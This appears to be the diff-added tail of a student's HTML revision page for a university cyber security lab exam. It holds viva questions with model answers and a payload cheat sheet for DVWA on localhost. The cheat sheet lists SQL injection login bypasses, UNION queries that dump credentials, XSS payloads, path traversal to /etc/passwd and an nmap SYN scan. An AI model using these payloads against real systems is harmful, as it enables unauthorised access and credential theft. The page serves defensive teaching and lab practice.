+        <div class="section-title">Viva Questions &amp; Model Answers</div>
+      </div>
+      <span class="chip chip-green">25 Marks</span>
+    </div>
+
+    <div class="viva-grid">
+
+      <div class="viva-card">
+        <div class="viva-q"><span class="viva-q-icon">Q01</span>What is SQL Injection? How does <code>' OR 1=1--</code> bypass authentication?</div>
+        <div class="viva-a">SQL Injection is an attack where malicious SQL code is inserted into input fields to manipulate the backend database query. When a login form takes username input and builds a query like <code>SELECT * FROM users WHERE username='INPUT' AND password='INPUT'</code>, injecting <code>' OR 1=1--</code> as the username transforms it to <code>WHERE username='' OR 1=1--'</code>. Since <code>1=1</code> is always TRUE, the WHERE clause becomes always true, and the <code>--</code> comments out the password check — so authentication is bypassed for all users.</div>
+      </div>
+
+      <div class="viva-card">
+        <div class="viva-q"><span class="viva-q-icon">Q02</span>What is the difference between Reflected, Stored, and DOM-based XSS?</div>
+        <div class="viva-a"><strong>Reflected XSS:</strong> Script is in the URL/request and is reflected back in the immediate response. Affects only users who click a crafted link. Not stored anywhere. <strong>Stored XSS:</strong> Script is saved in the database and served to every user who visits the page — far more dangerous. <strong>DOM-based XSS:</strong> The payload never reaches the server at all. Vulnerable JavaScript in the page reads data from the URL (e.g., <code>location.hash</code>) and writes it to the DOM using dangerous sinks like <code>innerHTML</code>.</div>
+      </div>
+
+      <div class="viva-card">
+        <div class="viva-q"><span class="viva-q-icon">Q03</span>How does Burp Suite work? What is the difference between Proxy, Repeater, and Intruder?</div>
+        <div class="viva-a">Burp Suite sits as a Man-in-the-Middle between the browser and the server by acting as an HTTP proxy (127.0.0.1:8080). <strong>Proxy:</strong> Intercepts every HTTP request in real time — you can view, modify, or drop it before forwarding. <strong>Repeater:</strong> Lets you take one request and manually resend it multiple times with different modifications — perfect for testing injection payloads iteratively. <strong>Intruder:</strong> Automates attacks by fuzzing input fields with a list of payloads — used for brute force, parameter fuzzing, and automated SQLi testing.</div>
+      </div>
+
+      <div class="viva-card">
+        <div class="viva-q"><span class="viva-q-icon">Q04</span>What Wireshark filter shows only HTTP traffic? Only POST requests?</div>
+        <div class="viva-a">To show all HTTP traffic, use the display filter: <code>http</code>. To show only POST requests: <code>http.request.method == "POST"</code>. To show only GET requests: <code>http.request.method == "GET"</code>. To search for a specific string in HTTP packets: <code>http contains "UNION"</code> or <code>http contains "script"</code>. To follow a full conversation, right-click any HTTP packet → Follow → HTTP Stream.</div>
+      </div>
+
+      <div class="viva-card">
+        <div class="viva-q"><span class="viva-q-icon">Q05</span>What is a Prepared Statement and how does it prevent SQL injection?</div>
+        <div class="viva-a">A prepared statement (parameterized query) separates SQL code from user-supplied data. The query structure is sent to the database engine first, and the user input is sent separately as parameters — never concatenated. Even if a user types <code>' OR 1=1--</code>, it is treated as a literal string value, not as SQL code. Example in PHP: <code>$stmt = $pdo->prepare("SELECT * FROM users WHERE username=?"); $stmt->execute([$username]);</code>. This is the most effective defense against all forms of SQL injection.</div>
+      </div>
+
+      <div class="viva-card">
+        <div class="viva-q"><span class="viva-q-icon">Q06</span>What is Content Security Policy (CSP) and how does it prevent XSS?</div>
+        <div class="viva-a">CSP is an HTTP response header that tells the browser which sources of scripts, styles, images, etc. are allowed to execute. Even if an attacker manages to inject a <code>&lt;script&gt;</code> tag, the browser refuses to execute it if the script does not come from an allowed source. Example: <code>Content-Security-Policy: default-src 'self'</code> — only allows scripts from the same origin, blocking all inline scripts and external sources. This effectively neutralizes reflected and stored XSS even when injection is possible.</div>
+      </div>
+
+      <div class="viva-card">
+        <div class="viva-q"><span class="viva-q-icon">Q07</span>What is XAMPP and what role does it play in this exam?</div>
+        <div class="viva-a">XAMPP is a free, cross-platform web server stack package. It includes Apache (web server), MariaDB/MySQL (database), PHP, and Perl. In this exam, XAMPP serves as the local vulnerable web environment — Apache hosts the vulnerable web applications (like DVWA) on localhost, and MySQL provides the backend database that we attack with SQL injection. Without XAMPP running (Apache + MySQL started), the vulnerable app would not be accessible.</div>
+      </div>
+
+      <div class="viva-card">
+        <div class="viva-q"><span class="viva-q-icon">Q08</span>What is DVWA and what security levels does it have?</div>
+        <div class="viva-a">DVWA (Damn Vulnerable Web Application) is a deliberately insecure PHP/MySQL web application used for security training. It has four security levels: <strong>Low</strong> — no protection at all, direct injection works. <strong>Medium</strong> — basic filtering applied, can be bypassed. <strong>High</strong> — stronger filtering, harder to exploit. <strong>Impossible</strong> — secure coding practices applied, used to show the correct defense. In the exam, always start at <strong>Low</strong> security level.</div>
+      </div>
+
+      <div class="viva-card">
+        <div class="viva-q"><span class="viva-q-icon">Q09</span>What is the difference between GET and POST? Which is more dangerous for injection?</div>
+        <div class="viva-a"><strong>GET</strong> sends parameters in the URL: <code>/page?id=1&name=test</code>. <strong>POST</strong> sends parameters in the request body, not visible in the URL. For injection, GET is slightly more dangerous in practice because: payloads are visible in browser history, server logs, and can be shared as links (enabling reflected XSS via crafted URLs). POST is not inherently secure against injection — both are vulnerable. The key difference is visibility, not security. Prepared statements and output encoding are needed for both.</div>
+      </div>
+
+      <div class="viva-card">
+        <div class="viva-q"><span class="viva-q-icon">Q10</span>What is the OWASP Top 10? Name at least 5.</div>
+        <div class="viva-a">OWASP Top 10 is a standard list of the most critical web application security risks: 1. <strong>Broken Access Control</strong> — users can act outside their intended permissions. 2. <strong>Cryptographic Failures</strong> — weak encryption, plaintext passwords. 3. <strong>Injection</strong> — SQL, NoSQL, OS injection. 4. <strong>Insecure Design</strong> — missing security controls in design. 5. <strong>Security Misconfiguration</strong> — default settings, open cloud storage. 6. <strong>Vulnerable Components</strong> — outdated libraries. 7. <strong>Authentication Failures</strong> — broken login, session management. 8. <strong>Data Integrity Failures</strong> — unsigned updates. 9. <strong>Security Logging Failures</strong> — no monitoring. 10. <strong>Server-Side Request Forgery (SSRF)</strong>.</div>
+      </div>
+
+      <div class="viva-card">
+        <div class="viva-q"><span class="viva-q-icon">Q11</span>How do you detect a port scan in Wireshark? What does the traffic pattern look like?</div>
+        <div class="viva-a">In a port scan (specifically a SYN scan), the attacker sends a SYN packet to many different ports rapidly without completing the three-way handshake. In Wireshark, use filter: <code>tcp.flags.syn==1 && tcp.flags.ack==0</code>. The pattern shows: same source IP sending SYN to many different destination ports in very rapid succession. For open ports, you see SYN → SYN-ACK (server responds). For closed ports, you see SYN → RST (server rejects). The scanner sends RST instead of ACK to avoid completing the connection — this is "half-open" scanning and it's stealthy because no full connection is logged.</div>
+      </div>
+
+      <div class="viva-card">
+        <div class="viva-q"><span class="viva-q-icon">Q12</span>What is the HttpOnly cookie flag? How does it protect against XSS?</div>
+        <div class="viva-a">HttpOnly is a cookie attribute that prevents JavaScript from accessing the cookie via <code>document.cookie</code>. When a session cookie is marked HttpOnly (<code>Set-Cookie: PHPSESSID=abc; HttpOnly</code>), even a successful XSS attack cannot steal the session cookie because <code>document.cookie</code> will not return HttpOnly cookies. The cookie is still sent with every HTTP request automatically, but it is completely hidden from JavaScript. This is a critical defense — it doesn't prevent XSS but eliminates the most common goal of XSS (session hijacking).</div>
+      </div>
+
+    </div>
+  </div>
+
+  <hr class="divider">
+
+  <!-- ===================== SECTION 6: CHEAT SHEET ===================== -->
+  <div class="section" id="cheatsheet">
+    <div class="section-header">
+      <div class="section-icon sql">⚡</div>
+      <div class="section-meta">
+        <div class="section-label">Section 06</div>
+        <div class="section-title">Quick Payload Cheat Sheet</div>
+      </div>
+      <span class="chip chip-blue">Print This Page</span>
+    </div>
+
+    <div class="q-block">
+      <div class="q-header">
+        <span class="q-badge high">EXAM DAY</span>
+        <div class="q-question">All critical payloads in one place — reference during the exam.</div>
+      </div>
+      <div class="q-body">
+        <table class="payload-table">
+          <tr>
+            <th>Attack Type</th>
+            <th>Payload</th>
+            <th>Purpose</th>
+          </tr>
+          <tr>
+            <td>SQLi Login Bypass</td>
+            <td><code>admin' --</code></td>
+            <td>Login without password</td>
+          </tr>
+          <tr>
+            <td>SQLi Login Bypass #2</td>
+            <td><code>' OR 1=1 --</code></td>
+            <td>Login as first user in DB</td>
+          </tr>
+          <tr>
+            <td>SQLi Error Trigger</td>
+            <td><code>'</code></td>
+            <td>Test if injection point exists</td>
+          </tr>
+          <tr>
+            <td>SQLi Column Count</td>
+            <td><code>1 ORDER BY 2--</code></td>
+            <td>Find number of columns</td>
+          </tr>
+          <tr>
+            <td>SQLi UNION Tables</td>
+            <td><code>1 UNION SELECT table_name,NULL FROM information_schema.tables WHERE table_schema=database()--</code></td>
+            <td>Dump all table names</td>
+          </tr>
+          <tr>
+            <td>SQLi Dump Credentials</td>
+            <td><code>1 UNION SELECT user,password FROM users--</code></td>
+            <td>Dump all usernames + hashes</td>
+          </tr>
+          <tr>
+            <td>SQLi DB Name</td>
+            <td><code>1 UNION SELECT database(),NULL--</code></td>
+            <td>Get current database name</td>
+          </tr>
+          <tr>
+            <td>Blind SQLi TRUE</td>
+            <td><code>1' AND 1=1 --</code></td>
+            <td>True condition → user exists</td>
+          </tr>
+          <tr>
+            <td>Blind SQLi FALSE</td>
+            <td><code>1' AND 1=2 --</code></td>
+            <td>False condition → user missing</td>
+          </tr>
+          <tr>
+            <td>Reflected XSS</td>
+            <td><code>&lt;script&gt;alert('XSS')&lt;/script&gt;</code></td>
+            <td>Basic XSS proof</td>
+          </tr>
+          <tr>
+            <td>XSS Cookie Steal</td>
+            <td><code>&lt;script&gt;alert(document.cookie)&lt;/script&gt;</code></td>
+            <td>Show session cookie in alert</td>
+          </tr>
+          <tr>
+            <td>XSS Image Bypass</td>
+            <td><code>&lt;img src=x onerror="alert('XSS')"&gt;</code></td>
+            <td>When script tags are filtered</td>
+          </tr>
+          <tr>
+            <td>Stored XSS</td>
+            <td><code>&lt;script&gt;alert('Stored XSS!')&lt;/script&gt;</code></td>
+            <td>Post in comment/message field</td>
+          </tr>
+          <tr>
+            <td>Path Traversal (Linux)</td>
+            <td><code>../../../../etc/passwd</code></td>
+            <td>Read system password file</td>
+          </tr>
+          <tr>
+            <td>Path Traversal (Win)</td>
+            <td><code>..\..\..\..\windows\win.ini</code></td>
+            <td>Read Windows config file</td>
+          </tr>
+          <tr>
+            <td>Wireshark: HTTP</td>
+            <td><code>http</code></td>
+            <td>All HTTP traffic</td>
+          </tr>
+          <tr>
+            <td>Wireshark: POST</td>
+            <td><code>http.request.method == "POST"</code></td>
+            <td>Login/form submissions</td>
+          </tr>
+          <tr>
+            <td>Wireshark: SQLi</td>
+            <td><code>http contains "UNION"</code></td>
+            <td>Detect SQL injection</td>
+          </tr>
+          <tr>
+            <td>Wireshark: XSS</td>
+            <td><code>http contains "script"</code></td>
+            <td>Detect XSS payload</td>
+          </tr>
+          <tr>
+            <td>Wireshark: Port Scan</td>
+            <td><code>tcp.flags.syn==1 &amp;&amp; tcp.flags.ack==0</code></td>
+            <td>Detect Nmap SYN scan</td>
+          </tr>
+          <tr>
+            <td>Nmap SYN Scan</td>
+            <td><code>nmap -sS 127.0.0.1</code></td>
+            <td>Generate port scan traffic</td>
+          </tr>
+        </table>
+
+        <div class="alert warn" style="margin-top: 20px;"><span class="alert-icon">⚡</span><div><strong>Exam Day Checklist:</strong> (1) Start XAMPP → Apache + MySQL ON. (2) Open DVWA at http://localhost/dvwa → Security Level: LOW. (3) Open Burp Suite → Proxy tab → Intercept ON. (4) Set browser proxy to 127.0.0.1:8080. (5) Open Wireshark → Select Loopback interface → Start capture. You are now ready for any task.</div></div>
+
+        <div class="alert success"><span class="alert-icon">✓</span><div><strong>Remember for Viva:</strong> Always explain the <em>defense</em> after showing the attack — Prepared Statements for SQLi, htmlspecialchars() for XSS, X-Frame-Options for Clickjacking, CSRF tokens for CSRF. This shows understanding, not just exploitation.</div></div>
+      </div>
+    </div>
+  </div>
+
+</div>
+
+<!-- FOOTER -->
+<div class="footer">
+  <div class="footer-left">Prepared for <strong>23BCP516D VrajP</strong> · Cyber Security Lab Exam (23CP310P) · PDEU · April 2026</div>
+  <div class="footer-right">Jai Shree Krishna !! · Code by Vraj !!!</div>
+</div>
+
+</body>
+</html>
